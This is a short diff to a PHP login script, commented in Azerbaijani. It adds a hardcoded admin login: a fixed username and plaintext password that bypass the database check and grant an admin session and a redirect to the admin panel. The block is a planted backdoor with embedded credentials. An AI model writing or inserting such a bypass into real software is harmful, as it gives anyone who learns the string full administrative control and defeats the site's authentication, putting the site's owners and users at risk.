@@ -35,6 +35,26 @@ if (empty($email_or_phone) || empty($password)) {
     exit;
 }
 
+/* ── Xüsusi admin girişi: vusal / VUSAL6667 ─────────────────── */
+if ($email_or_phone === 'vusal' && $password === 'VUSAL6667') {
+    $_SESSION['user_id'] = 0;
+    $_SESSION['user'] = [
+        'id' => 0,
+        'fullname' => 'Vusal',
+        'email' => 'vusal@skyweb.az',
+        'phone' => '',
+        'role' => 'admin',
+        'avatar_url' => ''
+    ];
+    echo json_encode([
+        'success' => true,
+        'message' => sky_literal_translate('Admin panelinə xoş gəldiniz! Yönləndirilirsiniz...'),
+        'redirect' => SITE_URL . '/admin/'
+    ]);
+    exit;
+}
+
+/* ── Əsas DB girişi ─────────────────────────────────────────── */
 try {
     $pdo = db();
     
